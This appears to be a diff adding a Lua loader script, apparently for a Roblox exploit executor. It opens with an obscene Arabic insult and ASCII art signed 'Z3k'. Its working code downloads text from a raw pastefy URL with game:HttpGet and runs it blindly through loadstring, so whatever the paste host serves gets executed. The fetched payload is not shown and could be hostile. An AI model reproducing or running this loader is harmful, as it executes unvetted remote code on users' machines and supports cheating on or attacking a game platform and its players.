@@ -1,0 +1,37 @@
+-- كسمينك
+--[[
+        _nnnn_                      
+        dGGGGMMb     ,"""""""""""""".
+       @p~qp~~qMb    | Z3k |
+       M|@||@) M|   _;..............'
+       @,----.JM| -'
+      JS^\__/  qKL
+     dZP        qKRb
+    dZP          qKKb
+   fZP            SMMb
+   HZM             MMMM
+   FqM            MMMM
+ __| ".        |\dS"qML
+ |    `.       | `' \Zq
+_)      \.___.,|     .'
+\____   )MMMMMM|   .'
+     `-'       `--' hjm
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+]]
+
+local url = "https://pastefy.app/JxED3UbG/raw"
+
+local success, response = pcall(function()
+    return game:HttpGet(url)
+end)
+
+if success and response then
+    local func, err = loadstring(response)
+    if func then
+        func()
+    else
+        warn("[Loader Error] Syntax/Load failed: " .. tostring(err))
+    end
+else
+    warn("[Loader Error] Failed to fetch script from URL: " .. tostring(response))
+end
